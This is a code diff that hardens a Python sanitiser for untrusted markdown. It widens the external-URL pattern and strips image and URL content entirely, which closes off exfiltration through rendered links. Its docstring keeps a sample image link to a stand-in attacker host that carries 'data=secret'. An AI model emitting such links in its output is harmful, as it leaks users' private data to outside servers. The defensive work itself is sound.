@@ -23,7 +23,7 @@ _MARKDOWN_IMAGE_PATTERN: Final[re.Pattern[str]] = re.compile(
 
 # External URL patterns (http://, https://, ftp://)
 _EXTERNAL_URL_PATTERN: Final[re.Pattern[str]] = re.compile(
-    r"(?:https?|ftp)://[^\s<>\"]+",
+    r"(?:(?:https?|ftp):)?//[^\s<>\"]+|(?<![\w.])www\.[^\s<>\"]+",
     re.IGNORECASE,
 )
 
@@ -76,7 +76,7 @@ def neutralize_untrusted_markdown(text: str, *, integrity: str = "UNTRUSTED") ->
 
     Example:
         >>> neutralize_untrusted_markdown("See ![img](http://evil.com/exfil?data=secret)")
-        "See [image removed: http://evil.com/exfil?data=secret]"
+        "See [image removed]"
     """
     if not text or not isinstance(text, str):
         return text
@@ -88,10 +88,11 @@ def neutralize_untrusted_markdown(text: str, *, integrity: str = "UNTRUSTED") ->
     # For UNTRUSTED sources, neutralize image syntax
     if integrity == "UNTRUSTED":
         # Replace markdown images with safe notice
-        text = _MARKDOWN_IMAGE_PATTERN.sub(lambda m: f"[image removed: {m.group(2)}]", text)
+        text = _MARKDOWN_IMAGE_PATTERN.sub("[image removed]", text)
+        text = text.replace("![", "!(image) [")
 
         # Mark or escape external URLs to prevent clickable exfiltration
-        text = _EXTERNAL_URL_PATTERN.sub(lambda m: f"[external-url: {m.group(0)}]", text)
+        text = _EXTERNAL_URL_PATTERN.sub("[external-url: removed]", text)
 
     # For LOCAL_VERIFIED, apply lighter neutralization (strip images but keep URLs)
     elif integrity == "LOCAL_VERIFIED":
